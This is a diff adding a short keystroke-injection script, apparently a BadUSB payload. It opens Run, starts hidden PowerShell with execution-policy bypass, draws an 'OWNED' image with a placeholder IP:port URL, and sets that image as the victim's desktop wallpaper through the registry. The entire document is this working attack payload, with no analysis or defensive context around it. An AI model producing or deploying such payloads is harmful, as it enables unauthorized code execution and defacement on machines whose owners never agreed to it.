@@ -1,0 +1,16 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$b=[Drawing.Bitmap]::new(1920,1080);$g=[Drawing.Graphics]::FromImage($b);$g.Clear([Drawing.Co
+STRING lor]::FromArgb(10,10,30));$f=[Drawing.Font]::new('Consolas',40,[Drawing.FontStyle]::Bold);$g.Dr
+STRING awString('OWNED',
+STRING  $f, [Drawing.Brushes]::Red, 100, 400);$g.DrawString('http://#IP#:#PORT#/',
+STRING  [Drawing.Font]::new('Consolas',20), [Drawing.Brushes]::White, 100,
+STRING  520);$b.Save($env:TEMP+'\w.png');Add-Type -AssemblyName System.Windows.Forms;Set-ItemProperty
+STRING  'HKCU:\Control Panel\Desktop' Wallpaper $env:TEMP+'\w.png';rundll32
+STRING  user32.dll,UpdatePerUserSystemParameters"
+ENTER
+DELAY 2500
+ALT y
